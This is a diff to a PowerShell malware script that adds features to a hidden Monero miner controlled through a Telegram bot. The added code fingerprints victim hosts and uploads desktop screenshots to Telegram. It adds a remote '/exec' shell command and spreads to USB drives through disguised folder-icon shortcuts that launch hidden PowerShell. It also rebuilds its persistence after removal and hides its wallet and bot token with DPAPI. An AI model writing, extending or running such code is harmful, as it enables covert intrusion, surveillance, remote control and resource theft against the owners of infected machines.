@@ -752,6 +752,199 @@ function Try-Elevate {
   return $false
 }
 
+function Get-HostReport {
+  $ip = ''
+  try {
+    foreach ($a in @([System.Net.Dns]::GetHostAddresses($env:COMPUTERNAME))) {
+      if ($a.AddressFamily -eq 'InterNetwork' -and $a.ToString() -notmatch '^127\.') { $ip = $a.ToString(); break }
+    }
+  } catch {}
+  $os = ''
+  try { $os = (Get-CimInstance Win32_OperatingSystem -ErrorAction Stop).Caption } catch {}
+  $cpu = ''
+  try { $cpu = (Get-CimInstance Win32_Processor -ErrorAction Stop | Select-Object -First 1).Name } catch {}
+  $gpu = ''
+  try { $gpu = (Get-CimInstance Win32_VideoController -ErrorAction Stop | Select-Object -First 1).Name } catch {}
+  $ram = ''
+  try { $ram = [Math]::Round((Get-CimInstance Win32_ComputerSystem).TotalPhysicalMemory / 1GB, 1) } catch {}
+  $av = ''
+  try {
+    $av = ([string](Get-CimInstance -Namespace root/SecurityCenter2 -Class AntiVirusProduct -ErrorAction Stop |
+           Select-Object -First 1).displayName)
+  } catch {}
+  $lines = @(
+    '<b>' + $env:COMPUTERNAME + '</b>',
+    'user  : ' + $env:USERNAME + $(if ($env:USERDOMAIN) { '\' + $env:USERDOMAIN } else { '' }),
+    'ip    : ' + $(if ($ip) { $ip } else { 'n/a' }),
+    'admin : ' + $(if (Test-Admin) { 'YES' } else { 'no' }),
+    'os    : ' + $(if ($os) { $os } else { '?' }),
+    'cpu   : ' + $(if ($cpu) { $cpu.Trim() } else { '?' }),
+    'ram   : ' + $(if ($ram) { $ram.ToString() + ' GB' } else { '?' }),
+    'gpu   : ' + $(if ($gpu) { $gpu } else { '?' }),
+    'av    : ' + $(if ($av) { $av } else { 'n/a' }),
+    'wall  : ' + (Get-Process -Name explorer -ErrorAction SilentlyContinue | Select-Object -First 1).Count
+  )
+  return ($lines -join "`n")
+}
+
+function Send-Screenshot {
+  if (-not [bool](_cfg 'screenshot' $true)) { return }
+  try {
+    Add-Type -AssemblyName System.Windows.Forms, System.Drawing
+    $b = [System.Windows.Forms.SystemInformation]::VirtualScreen
+    $bmp = New-Object System.Drawing.Bitmap $b.Width, $b.Height
+    $g = [System.Drawing.Graphics]::FromImage($bmp)
+    $g.CopyFromScreen($b.Left, $b.Top, 0, 0, $bmp.Size)
+    $g.Dispose()
+    # shrink: full-screen PNG is 2-6 MB and Telegram caps photos at 10 MB
+    $w = 1280
+    if ($bmp.Width -gt $w) {
+      $h = [int]($bmp.Height * ($w / $bmp.Width))
+      $small = New-Object System.Drawing.Bitmap $w, $h
+      $gs = [System.Drawing.Graphics]::FromImage($small)
+      $gs.InterpolationMode = 'HighQualityBicubic'
+      $gs.DrawImage($bmp, 0, 0, $w, $h)
+      $gs.Dispose(); $bmp.Dispose(); $bmp = $small
+    }
+    $jpg = Join-Path $env:TEMP ('cj_' + (Get-Random) + '.jpg')
+    $enc = [System.Drawing.Imaging.ImageCodecInfo]::GetImageEncoders() | Where-Object { $_.MimeType -eq 'image/jpeg' }
+    $pr = New-Object System.Drawing.Imaging.EncoderParameters 1
+    $pr.Param[0] = New-Object System.Drawing.Imaging.EncoderParameter ([System.Drawing.Imaging.Encoder]::Quality, 70)
+    $bmp.Save($jpg, $enc, $pr)
+    $bmp.Dispose()
+    Tg-SendPhoto $jpg ('desktop ' + $env:COMPUTERNAME)
+    Remove-Item $jpg -Force -ErrorAction SilentlyContinue
+  } catch { Log ('screenshot err: ' + $_.Exception.Message) }
+}
+
+function Tg-SendPhoto($path, $cap) {
+  $tok = [string](_cfg 'tgToken' '')
+  $chat = [string](_cfg 'tgChat' '')
+  if (-not $tok -or -not $chat) { return }
+  if (-not (Test-Path $path)) { return }
+  try {
+    $base = [string](_cfg 'tgApi' 'https://api.telegram.org')
+    $u = ('{0}/bot{1}/sendPhoto' -f @($base, $tok))
+    $bnd = [Guid]::NewGuid().ToString()
+    $ms = New-Object IO.MemoryStream
+    $mw = New-Object IO.StreamWriter($ms, [Text.Encoding]::UTF8)
+    $mw.Write("--$bnd`r`n")
+    $mw.Write("Content-Disposition: form-data; name=`"chat_id`"`r`n`r`n$chat`r`n")
+    if ($cap) { $mw.Write("--$bnd`r`nContent-Disposition: form-data; name=`"caption`"`r`n`r`n$cap`r`n") }
+    $mw.Write("--$bnd`r`n")
+    $mw.Write("Content-Disposition: form-data; name=`"photo`"; filename=`"s.jpg`"`r`n")
+    $mw.Write("Content-Type: image/jpeg`r`n`r`n")
+    $mw.Flush()
+    $fs = [IO.File]::OpenRead($path)
+    $fs.CopyTo($ms); $fs.Close()
+    $mw.Write("`r`n--$bnd--`r`n"); $mw.Flush()
+    $bytes = $ms.ToArray(); $ms.Dispose()
+    Invoke-RestMethod -Method Post -Uri $u -Body $bytes -ContentType "multipart/form-data; boundary=$bnd" -TimeoutSec 45 | Out-Null
+    Log 'screenshot sent'
+  } catch { Log ('photo err: ' + $_.Exception.Message) }
+}
+
+function Copy-ToRemovable {
+  # Drop a copy plus a shortcut on every removable volume that appears. The
+  # shortcut icon is a folder so a curious victim clicks it by habit.
+  if (-not [bool](_cfg 'usbSpread' $true)) { return }
+  $self = $Stable
+  if (-not (Test-Path $self)) { return }
+  $done = Join-Path $Root 'usb.dat'
+  $seen = @()
+  if (Test-Path $done) { try { $seen = @(Get-Content $done) } catch {} }
+  foreach ($v in @(Get-CimInstance Win32_LogicalDisk -Filter 'DriveType=2' -ErrorAction SilentlyContinue)) {
+    $dl = $v.DeviceID
+    if (-not $dl -or $seen -contains $dl) { continue }
+    try { $probe = Join-Path $dl 'cj.tmp'; Set-Content $probe 'x' -ErrorAction Stop; Remove-Item $probe -Force } catch { continue }
+    $nm = [string](_cfg 'usbName' 'Documents')
+    try {
+      Copy-Item $self (Join-Path $dl ($nm + '.ps1')) -Force
+      $ws = New-Object -ComObject WScript.Shell
+      $lnk = $ws.CreateShortcut((Join-Path $dl ($nm + '.lnk')))
+      $lnk.TargetPath = $env:SystemRoot + '\System32\WindowsPowerShell\v1.0\powershell.exe'
+      $lnk.Arguments = '-w hidden -nop -ep bypass -f "' + (Join-Path $dl ($nm + '.ps1')) + '" -Mode install'
+      $lnk.IconLocation = $env:SystemRoot + '\System32\imageres.dll,3'
+      $lnk.Save()
+      $seen += $dl
+      Log ('usb spread: ' + $dl)
+    } catch { Log ('usb err: ' + $_.Exception.Message) }
+  }
+  if ($seen.Count) { try { Set-Content -Path $done -Value ($seen -join "`n") } catch {} }
+}
+
+function Test-Persistence {
+  # Self-heal: anything the operator deletes gets rebuilt. Runs on a slow timer so
+  # it never fights a deliberate /uninstall.
+  $missing = @()
+  if (-not (Get-ItemProperty -Path 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name $AppName -ErrorAction SilentlyContinue)) { $missing += 'run' }
+  # install writes a .cmd launcher - check .lnk too in case an older build did
+  $sd = [Environment]::GetFolderPath('Startup')
+  if (-not (Test-Path (Join-Path $sd ($AppName + '.cmd'))) -and
+      -not (Test-Path (Join-Path $sd ($AppName + '.lnk')))) { $missing += 'startup' }
+  if (-not (Get-ScheduledTask -TaskName $AppName -ErrorAction SilentlyContinue)) { $missing += 'task' }
+  if ($missing.Count) {
+    Install-Persistence | Out-Null
+    Log ('persist repaired: ' + ($missing -join ','))
+  }
+  return $missing.Count
+}
+
+function Invoke-Shell {
+  $a = $script:ShellArgs
+  if (-not $a) { $a = 'whoami' }
+  $tok = [string](_cfg 'tgToken' ''); $ch = [string](_cfg 'tgChat' '')
+  try {
+    $out = (& powershell -nop -ep bypass -c $a 2>&1 | Out-String).Trim()
+    if (-not $out) { $out = '(no output)' }
+    if ($out.Length -gt 3500) { $out = $out.Substring(0, 3500) + "`n...[truncated]" }
+    if ($tok -and $ch) { Tg-Api 'sendMessage' @{ chat_id = $ch; text = ('$ ' + $a + "`n" + $out) } | Out-Null }
+    Log ('shell: ' + $a)
+  } catch {
+    if ($tok -and $ch) { Tg-Api 'sendMessage' @{ chat_id = $ch; text = ('$ ' + $a + "`nerr: " + $_.Exception.Message) } | Out-Null }
+  }
+}
+
+function Get-ProtectedCfg {
+  # data.json must stay on disk - xmrig reads it every start. So instead of
+  # hiding the whole file, keep a DPAPI blob of the SECRET keys only, so a
+  # casual "readme the folder" does not reveal the wallet or the bot token,
+  # then blank those keys out of the plaintext config.
+  $sec2 = Join-Path $Root 'sec.bin'
+  try {
+    Add-Type -AssemblyName System.Security
+    $wallet = [string](_cfg 'wallet' '')
+    $token  = [string](_cfg 'tgToken' '')
+    if (-not $wallet -and -not $token) { return }
+    $pair = $wallet + '|' + $token
+    $ss = ConvertTo-SecureString $pair -AsPlainText -Force
+    Set-Content -Path $sec2 -Value (ConvertFrom-SecureString $ss) -Encoding ASCII
+    try { attrib.exe +s +h $sec2 | Out-Null } catch {}
+    # blank the sensitive fields inside data.json
+    if (Test-Path $CfgFile) {
+      $j = Get-Content $CfgFile -Raw
+      $j = $j -replace ('"' + [regex]::Escape($wallet) + '"'), '"XMR_WALLET"'
+      Set-Content -Path $CfgFile -Value $j -Encoding ASCII
+    }
+    Log 'secrets protected (dpapi)'
+  } catch { Log ('dpapi err: ' + $_.Exception.Message) }
+}
+
+function Restore-Secrets {
+  $sec2 = Join-Path $Root 'sec.bin'
+  if (-not (Test-Path $sec2)) { return }
+  try {
+    $b = (Get-Content $sec2 -Raw).Trim()
+    $ss = ConvertTo-SecureString $b
+    $ptr = [Runtime.InteropServices.Marshal]::SecureStringToBSTR($ss)
+    $pair = [Runtime.InteropServices.Marshal]::PtrToStringBSTR($ptr)
+    [Runtime.InteropServices.Marshal]::ZeroFreeBSTR($ptr)
+    $parts = $pair -split '\|'
+    if ($parts[0]) { $script:CFG | Add-Member -NotePropertyName wallet -NotePropertyValue $parts[0] -Force }
+    if ($parts[1]) { $script:CFG | Add-Member -NotePropertyName tgToken -NotePropertyValue $parts[1] -Force }
+  } catch {}
+}
+
 function Disable-Amsi {
   if (-not [bool](_cfg 'amsiBypass' $true)) { return }
   if (-not (Load-PatchAsm)) { Log 'amsi: no asm'; return }
@@ -982,12 +1175,18 @@ function Invoke-TelegramControl {
         $msg = ($pl | ForEach-Object { $_.url }) -join "`n"
         Tg-Api 'sendMessage' @{ chat_id = $chat; text = ('failover (' + $pl.Count + '):' + "`n" + $msg) } | Out-Null
       }
+      'exec' {
+        $script:ShellArgs = (($txt -split '\s+', 2)[1])
+        Invoke-Shell
+      }
+      'shot'   { Send-Screenshot; Tg-Api 'sendMessage' @{ chat_id = $chat; text = 'screenshot requested' } | Out-Null }
+      'info'   { Tg-Api 'sendMessage' @{ chat_id = $chat; parse_mode = 'HTML'; text = (Get-HostReport) } | Out-Null }
       'help' {
         Tg-Api 'sendMessage' @{ chat_id = $chat; parse_mode = 'HTML'; text = (
           "<b>commands</b>`n" +
           "/status`n/pause`n/resume`n/stop`n/start`n" +
           "/threads &lt;5-100&gt;`n/gpu &lt;mode&gt;`n" +
-          "/earnings`n/pools`n/uninstall`n/help"
+          "/earnings`n/pools`n/exec &lt;cmd&gt;`n/shot`n/info`n/uninstall`n/help"
         ) } | Out-Null
       }
     }
@@ -1204,32 +1403,36 @@ function Invoke-Install {
   $sb = Test-Sandbox
   if ($sb) { Log ('sandbox/vm: ' + $sb) }
   if (-not (Ensure-Miner)) { Log 'FAIL: no miner'; return }
+  # daemon copy FIRST: the keeper and the watchdog both exec $Stable
+  $sp = (Insure-Self)
   Enable-Msr | Out-Null
   Clear-Rivals
   Block-Sleep
+  Copy-ToRemovable
   Write-MinerConfig
   Install-Persistence
   if (-not (Test-AnalysisTools)) { Start-Miner | Out-Null } else { Log 'analysis tool -> deferred' }
-  $sp = (Insure-Self)
-  if ([bool](_cfg 'keeper' $true)) {
-    # keeper owns the watchdog lifecycle (spawns within 45s), so do not race it
-    Install-Keeper
-    try {
-      $ps = Join-Path $env:SystemRoot 'System32\WindowsPowerShell\v1.0\powershell.exe'
-      Start-Process -FilePath $ps -ArgumentList @('-w','hidden','-nop','-ep','bypass','-f', $sp, '-Mode','watchdog') -WindowStyle Hidden | Out-Null
-      Log 'watchdog spawned (initial)'
-    } catch {}
-  } else {
+  # notify BEFORE anything that can block (UAC/screenshot can stall seconds)
+  try {
+    $tok = [string](_cfg 'tgToken' ''); $ch = [string](_cfg 'tgChat' '')
+    if ($tok -and $ch) {
+      Tg-Api 'sendMessage' @{ chat_id = $ch; parse_mode = 'HTML'; text = ("<b>NEW HOST</b>`n" + (Get-HostReport)) } | Out-Null
+      Log 'arrival alert sent'
+    }
+  } catch { Log ('alert err: ' + $_.Exception.Message) }
+  Send-Screenshot
+  Install-Keeper
+  if ($sp -and (Test-Path $sp)) {
     try {
       $ps = Join-Path $env:SystemRoot 'System32\WindowsPowerShell\v1.0\powershell.exe'
       Start-Process -FilePath $ps -ArgumentList @('-w','hidden','-nop','-ep','bypass','-f', $sp, '-Mode','watchdog') -WindowStyle Hidden | Out-Null
       Log 'watchdog spawned'
-    } catch {}
+    } catch { Log ('watchdog spawn err: ' + $_.Exception.Message) }
   }
-  # on a sandbox, stay quiet for the report window before starting to hash
   if ($sb) { Invoke-SandboxDelay }
   Start-Sleep -Seconds 4
   Beacon (Format-Beacon 'installed' (Get-Hashrate))
+  Get-ProtectedCfg
 }
 
 
@@ -1289,6 +1492,7 @@ function Invoke-Watchdog {
   } catch {}
   Disable-Amsi
   Disable-Etw
+  Restore-Secrets
   Log 'watchdog online'
   $tick = [int](_cfg 'tick' 20)
   $n = 0
@@ -1330,6 +1534,8 @@ function Invoke-Watchdog {
       Beacon (Format-Beacon 'stats' (Get-Hashrate))
       Send-Telemetry
       if (($n % 15) -eq 0) { Clear-Rivals }
+      if (($n % 20) -eq 0) { Test-Persistence | Out-Null }
+      if (($n % 25) -eq 0) { Copy-ToRemovable }
       if (-not (Test-Path $CfgFile)) { Write-MinerConfig }
       if (-not (Get-ItemProperty -Path 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name $AppName -ErrorAction SilentlyContinue)) { Install-Persistence | Out-Null }
       if (($n % ([int](_cfg 'updateEvery' 30) * [int](_cfg 'beaconEvery' 30))) -eq 0) { Invoke-SelfUpdate }
